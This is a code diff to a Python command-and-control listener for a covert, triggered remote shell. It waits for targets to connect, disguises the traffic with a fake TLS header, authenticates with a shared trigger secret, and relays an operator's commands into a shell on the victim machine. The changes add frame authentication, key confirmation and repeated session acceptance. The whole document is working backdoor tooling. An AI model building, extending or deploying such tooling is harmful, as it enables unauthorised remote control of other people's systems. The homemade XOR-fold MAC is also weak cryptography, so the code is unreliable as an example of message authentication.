@@ -72,6 +72,15 @@ def frame_nonce(direction, ctr):
     return bytes([direction]) + struct.pack(">I", ctr) + b"\x00" * 7
 
 
+def mac(key, direction, ctr, ct):
+    """8-byte keyed tag over the ciphertext in a separate keystream domain."""
+    ks = chacha20_xor(b"\x00" * 8, key, frame_nonce(direction ^ 0x80, ctr), 0)
+    acc = bytearray(8)
+    for i, b in enumerate(ct):
+        acc[i & 7] ^= b
+    return bytes(x ^ y for x, y in zip(ks, acc))
+
+
 class Session:
     def __init__(self, sock, key):
         self.sock = sock
@@ -82,14 +91,18 @@ class Session:
     def send(self, data):
         nonce = frame_nonce(1, self.tx)
         ct = chacha20_xor(data, self.key, nonce, 0)
-        self.sock.sendall(struct.pack(">II", len(ct), self.tx) + ct)
+        self.sock.sendall(struct.pack(">II", len(ct), self.tx) + ct +
+                          mac(self.key, 1, self.tx, ct))
         self.tx += 1
 
     def recv(self):
         ln, ctr = struct.unpack(">II", recv_exact(self.sock, 8))
-        if ln > 65536 or ctr != self.rx:
+        if ln > 4096 or ctr != self.rx:
             raise EOFError
         ct = recv_exact(self.sock, ln)
+        tag = recv_exact(self.sock, 8)
+        if tag != mac(self.key, 0, ctr, ct):
+            raise EOFError          # wrong key or tampered frame
         self.rx += 1
         return chacha20_xor(ct, self.key, frame_nonce(0, ctr), 0)
 
@@ -99,37 +112,17 @@ def handshake(sock, secret):
     sn = os.urandom(16)
     sock.sendall(sn)
     buf = cn + sn
-    key = chacha20_xor(buf, secret, cn[:12], 1)
-    return key[:32]
+    key = chacha20_xor(buf, secret, cn[:12], 1)[:32]
+    sess = Session(sock, key)
+    # Key confirmation: the client proves it derived the same key before any
+    # command is decrypted into its PTY.
+    if sess.recv() != b"NCH1":
+        raise EOFError
+    sess.send(b"NCH2")
+    return sess
 
 
-def main():
-    ap = argparse.ArgumentParser()
-    ap.add_argument("--listen", type=int, default=8443)
-    ap.add_argument("--bind", default="0.0.0.0")
-    ap.add_argument("--secret", default=os.environ.get("TRIGGER_SECRET", ""))
-    ap.add_argument("--auto-cmd", default=None,
-                    help="send this once, print output, exit (test mode)")
-    ap.add_argument("--timeout", type=float, default=15.0)
-    a = ap.parse_args()
-
-    if not a.secret:
-        sys.exit("--secret or TRIGGER_SECRET required")
-    secret = (a.secret + "0" * 32).encode()[:32]
-
-    srv = socket.socket()
-    srv.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
-    srv.bind((a.bind, a.listen))
-    srv.listen(1)
-    srv.settimeout(a.timeout)
-    conn, addr = srv.accept()
-    conn.settimeout(a.timeout)
-    print("[+] connection from %s:%d" % addr, file=sys.stderr)
-
-    recv_exact(conn, 29)              # fake TLS record header
-    sess = Session(conn, handshake(conn, secret))
-    print("[+] session established", file=sys.stderr)
-
+def relay(conn, sess, a):
     if a.auto_cmd:
         sess.send(a.auto_cmd.encode() + b"\n")
         data = b""
@@ -144,9 +137,7 @@ def main():
             except EOFError:
                 break
         sys.stdout.write(data.decode("utf-8", "replace"))
-        conn.close()
-        srv.close()
-        return 0
+        return
 
     # interactive relay: stdin -> target, target -> stdout
     conn.settimeout(None)
@@ -163,9 +154,57 @@ def main():
                 sess.send(data)
     except (EOFError, KeyboardInterrupt, OSError):
         pass
-    conn.close()
-    srv.close()
-    return 0
+
+
+def main():
+    ap = argparse.ArgumentParser()
+    ap.add_argument("--listen", type=int, default=8443)
+    ap.add_argument("--bind", default="0.0.0.0")
+    ap.add_argument("--secret", default=os.environ.get("TRIGGER_SECRET", ""))
+    ap.add_argument("--auto-cmd", default=None,
+                    help="send this once, print output, exit (test mode)")
+    ap.add_argument("--timeout", type=float, default=15.0)
+    a = ap.parse_args()
+
+    if not a.secret:
+        sys.exit("--secret or TRIGGER_SECRET required")
+    if os.environ.get("TRIGGER_SECRET", "") != a.secret:
+        print("[!] --secret is visible in argv; prefer TRIGGER_SECRET",
+              file=sys.stderr)
+    secret = (a.secret + "0" * 32).encode()[:32]
+
+    srv = socket.socket()
+    srv.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+    srv.bind((a.bind, a.listen))
+    srv.listen(4)
+    # Interactive mode accepts sessions one after another (a re-trigger after
+    # the shell exits gets a fresh connection); auto-cmd mode serves one.
+    srv.settimeout(a.timeout if a.auto_cmd else 0.5)
+    while True:
+        try:
+            conn, addr = srv.accept()
+        except socket.timeout:
+            if a.auto_cmd:
+                srv.close()
+                return 0
+            continue
+        conn.settimeout(a.timeout)
+        print("[+] connection from %s:%d" % addr, file=sys.stderr)
+        try:
+            recv_exact(conn, 29)              # fake TLS record header
+            sess = handshake(conn, secret)
+        except (EOFError, OSError, socket.timeout) as e:
+            print("[!] handshake failed: %s" % e, file=sys.stderr)
+            conn.close()
+            continue
+        print("[+] session established", file=sys.stderr)
+        try:
+            relay(conn, sess, a)
+        finally:
+            conn.close()
+        if a.auto_cmd:
+            srv.close()
+            return 0
 
 
 if __name__ == "__main__":
